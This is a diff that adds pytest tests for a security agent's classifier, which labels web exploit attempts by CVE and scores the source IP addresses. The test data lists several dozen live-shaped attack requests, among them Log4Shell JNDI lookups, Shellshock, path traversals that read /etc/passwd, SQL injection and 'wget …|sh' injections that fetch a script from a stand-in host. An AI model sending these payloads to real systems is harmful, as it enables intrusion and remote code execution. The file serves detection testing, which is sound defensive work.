@@ -386,3 +386,120 @@ def test_overlapping_blocklists_do_not_pose_as_three_confirmations(make_app):
         sc = cl.get("/api/ip/8.8.8.8").json()["score"]
         assert sc["score"] == 70 and sc["confidence"] == "low" and sc["independent"] == 1
         assert {b["counted_at"] for b in sc["breakdown"]} == {"full", "25%"}
+
+
+# ---- web exploit detection in the agent (agent 1.4) ----
+UA_BROWSER = "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36"
+EXPLOITS = [   # (method, request, user-agent, expected label start)
+    ("GET", "/?x=${jndi:ldap://203.0.113.5:1389/a}", "curl/8.0", "CVE-2021-44228"),
+    ("GET", "/?x=%24%7Bjndi%3Aldap%3A%2F%2F203.0.113.5%2Fa%7D", "x", "CVE-2021-44228"),
+    ("GET", "/?x=${${lower:j}ndi:${lower:l}dap://203.0.113.5/a}", "x", "CVE-2021-44228"),
+    ("GET", "/?x=${${::-j}${::-n}${::-d}${::-i}:rmi://203.0.113.5/a}", "x", "CVE-2021-44228"),
+    ("GET", "/", "${jndi:ldap://203.0.113.5/a}", "CVE-2021-44228"),                              # in the User-Agent
+    ("GET", "/", "() { :;}; /bin/bash -c 'id'", "CVE-2014-6271"),
+    ("POST", "/?class.module.classLoader.resources.context.parent.pipeline.first.pattern=x", "x", "CVE-2022-22965"),
+    ("GET", "/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php", "x", "CVE-2017-9841"),
+    ("GET", "/cgi-bin/.%2e/.%2e/.%2e/.%2e/bin/sh", "x", "CVE-2021-41773"),
+    ("GET", "/vpn/../vpns/portal/scripts/newbm.pl", "x", "CVE-2019-19781"),
+    ("GET", "/remote/fgt_lang?lang=/../../../..//////////dev/cmdb/sslvpn_websession", "x", "CVE-2018-13379"),
+    ("GET", "/dana-na/../dana/html5acc/guacamole/../../../../../../etc/passwd?/dana/html5acc/guacamole/", "x", "CVE-2019-11510"),
+    ("GET", "/tmui/login.jsp/..;/tmui/locallb/workspace/fileRead.jsp?fileName=/etc/passwd", "x", "CVE-2020-5902"),
+    ("POST", "/mgmt/tm/util/bash", "x", "CVE-2022-1388"),
+    ("GET", "/%24%7B%40java.lang.Runtime%40getRuntime%28%29.exec%28%22id%22%29%7D/", "x", "CVE-2022-26134"),
+    ("POST", "/pages/doenterpagevariables.action", "x", "CVE-2021-26084"),
+    ("GET", "/server-info.action?bootstrapStatusProvider.applicationConfig.setupComplete=false", "x", "CVE-2023-22515"),
+    ("GET", "/?id=%{(#_memberAccess['allowStaticMethodAccess']=true)}", "x", "CVE-2017-5638"),
+    ("GET", "/index.php?s=/Index/%5Cthink%5Capp/invokefunction&function=call_user_func_array", "x", "CVE-2018-20062"),
+    ("POST", "/GponForm/diag_Form?images/", "x", "CVE-2018-10561"),
+    ("PUT", "/SDK/webLanguage", "x", "CVE-2021-36260"),
+    ("GET", "/autodiscover/autodiscover.json?@evil.com/mapi/nspi/?&Email=a", "x", "CVE-2021-34473"),
+    ("GET", "/api/v1/totp/user-backup-code/../../license/keys-status/%3Bcurl", "x", "CVE-2023-46805"),
+    ("POST", "/_ignition/execute-solution", "x", "CVE-2021-3129"),
+    ("GET", "/cli?remoting=false", "x", "CVE-2024-23897"),
+    ("POST", "/webtools/control/ping?USERNAME&PASSWORD=x&requirePasswordChange=Y", "x", "CVE-2023-51467"),
+    ("GET", "/console/images/%252e%252e%252fconsole.portal?_nfpb=true", "x", "CVE-2020-14882"),
+    ("POST", "/picsdesc.xml", "x", "CVE-2014-8361"),
+    ("POST", "/index.php?-d+allow_url_include%3don+-d+auto_prepend_file%3dphp://input", "x", "CVE-2012-1823"),
+    ("GET", "/cgi-bin/luci/;stok=/locale?form=country&country=$(wget%20http://203.0.113.5/a.sh)", "x", "Command injection"),
+    ("GET", "/?cmd=;wget http://203.0.113.5/a.sh|sh", "x", "Command injection"),
+    ("GET", "/item.php?id=1+UNION+ALL+SELECT+NULL,NULL--", "x", "SQL injection"),
+    ("GET", "/item.php?id=1'%20or%201=1--", "x", "SQL injection"),
+    ("GET", "/download?file=../../../../etc/passwd", "x", "Path traversal"),
+]
+BENIGN = [
+    ("GET", "/", UA_BROWSER), ("GET", "/index.html", UA_BROWSER), ("GET", "/robots.txt", "Googlebot/2.1"),
+    ("GET", "/search?q=how+to+use+wget+and+curl", UA_BROWSER), ("GET", "/blog/how-to-use-curl-in-bash", UA_BROWSER),
+    ("GET", "/products?sort=price&order=desc&page=2", UA_BROWSER), ("POST", "/login", UA_BROWSER), ("POST", "/graphql", UA_BROWSER),
+    ("GET", "/api/v1/users?sort=name", UA_BROWSER), ("GET", "/cli/help", UA_BROWSER), ("GET", "/vpn/login", UA_BROWSER),
+    ("GET", "/console/login", UA_BROWSER), ("GET", "/download?file=report.pdf", UA_BROWSER), ("GET", "/wp-login.php", UA_BROWSER),
+    ("GET", "/docs/union-select-tutorial", UA_BROWSER), ("GET", "/files/../images/logo.png", UA_BROWSER),
+    ("GET", "/SDK/webLanguage", UA_BROWSER),            # Hikvision bug needs PUT
+    ("GET", "/picsdesc.xml", UA_BROWSER),               # Realtek bug needs POST
+]
+
+
+def test_every_exploit_signature_matches_a_real_request():
+    agent = _agent()
+    for method, uri, ua, want in EXPLOITS:
+        got = agent.classify_request(method, uri, ua)
+        assert got and got[0].startswith(want), (method, uri, got)
+    assert len({w for *_, w in EXPLOITS}) >= 28
+
+
+def test_ordinary_requests_are_not_flagged():
+    agent = _agent()
+    for method, uri, ua in BENIGN:
+        assert agent.classify_request(method, uri, ua) is None, (method, uri)
+
+
+def test_web_tail_reads_combined_logs(tmp_path):
+    import calendar
+    agent = _agent()
+    log = tmp_path / "access.log"
+    log.write_text("")
+    tail = agent.WebTail(str(log), 443)
+    tail.read()
+    ok = '45.33.32.156 - - [01/Dec/2026:10:00:00 +0000] "GET /?x=${jndi:ldap://203.0.113.5:1389/a} HTTP/1.1" 404 153 "-" "curl/8.0"\n'
+    with open(log, "a") as f:
+        f.write(ok)
+        f.write('8.8.8.8 - - [01/Dec/2026:12:00:00 +0200] "GET /vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php HTTP/1.1" 404 9 "-" "-"\n')
+        f.write('1.1.1.1 - - [01/Dec/2026:10:00:01 +0000] "GET /index.html HTTP/1.1" 200 5000 "-" "Mozilla/5.0"\n')        # normal
+        f.write('192.168.1.5 - - [01/Dec/2026:10:00:02 +0000] "GET /cli?remoting=false HTTP/1.1" 200 5 "-" "x"\n')       # private
+        f.write('2001:4860:4860::8888 - - [01/Dec/2026:10:00:03 +0000] "POST /_ignition/execute-solution HTTP/2.0" 404 5 "-" "x"\n')
+        f.write('9.9.9.9 - - [01/Dec/2026:10:00:04 +0000] "\\x16\\x03\\x01\\x02" 400 150 "-" "-"\n')                        # TLS junk
+        f.write('not a log line at all\n')
+        f.write('4.4.4.4 - - [01/Dec/2026:10:00:05 +0000] "GET /item.php?id=1 union select 1 HTTP/1.1" 200')               # partial: waits
+    r = tail.read()
+    assert [(x["ip"], x["category"], x["port"]) for x in r] == [
+        ("45.33.32.156", "web_exploit", 443), ("8.8.8.8", "web_exploit", 443), ("2001:4860:4860::8888", "web_exploit", 443)]
+    assert r[0]["detail"].startswith("CVE-2021-44228 Log4Shell | GET /?x=${jndi:ldap://203.0.113.5:1389/a}")
+    assert r[0]["ts"] == calendar.timegm((2026, 12, 1, 10, 0, 0)) and r[1]["ts"] == calendar.timegm((2026, 12, 1, 10, 0, 0))   # +0200 honoured
+    assert tail.take_private() == (1, "192.168.1.5")
+    with open(log, "a") as f:
+        f.write(' 5 "-" "-"\n')
+    assert [(x["ip"], x["category"]) for x in tail.read()] == [("4.4.4.4", "web_attack")]
+
+
+def test_web_exploits_score_list_and_read_well(authed, app):
+    s = mk(authed)
+    anon = TestClient(app, base_url="http://testserver")
+    ev = [{"ip": "45.33.32.156", "category": "web_exploit", "port": 443, "detail": "CVE-2021-44228 Log4Shell | GET /?x=${jndi:ldap://203.0.113.5/a}"},
+          {"ip": "8.8.8.8", "category": "web_exploit", "port": 443, "detail": "CVE-2021-44228 Log4Shell | GET /?y=${jndi:ldap://203.0.113.5/b}"},
+          {"ip": "8.8.4.4", "category": "web_exploit", "port": 80, "detail": "CVE-2022-1388 F5 BIG-IP iControl RCE | POST /mgmt/tm/util/bash"},
+          {"ip": "1.1.1.1", "category": "web_attack", "port": 80, "detail": "SQL injection attempt | GET /item.php?id=1 union select 1"}]
+    assert push(anon, s["token"], {"events": ev}).json()["accepted"] == 4
+    # scores: a known-exploit request is stronger than a generic injection pattern
+    assert authed.get("/api/ip/45.33.32.156").json()["score"]["score"] == 80
+    assert authed.get("/api/ip/1.1.1.1").json()["score"]["score"] == 55
+    rows = {e["ip"]: e for e in authed.get("/api/events?source=remote_sensors&limit=20").json()["events"]}
+    assert rows["45.33.32.156"]["doing"].startswith("Exploit attempt over HTTPS: CVE-2021-44228 Log4Shell | GET")
+    assert rows["1.1.1.1"]["doing"].startswith("Web attack over HTTP: SQL injection attempt")
+    what = authed.get("/api/ip/45.33.32.156").json()["activity"][0]["what"]
+    assert "match a known exploit" in what and "CVE-2021-44228 Log4Shell | GET" in what
+    ex = authed.get("/api/exploits?minutes=60").json()["exploits"]
+    assert [(e["name"], e["category"], e["count"], e["ips"]) for e in ex] == [
+        ("CVE-2021-44228 Log4Shell", "web_exploit", 2, 2), ("CVE-2022-1388 F5 BIG-IP iControl RCE", "web_exploit", 1, 1),
+        ("SQL injection attempt", "web_attack", 1, 1)]                       # real exploits first, then generic attacks
+    assert ex[0]["cves"] == ["CVE-2021-44228"]
+    assert authed.get("/api/exploits?minutes=0").status_code == 200          # clamped, not an error
+    assert TestClient(app, base_url="http://testserver").get("/api/exploits").status_code == 401
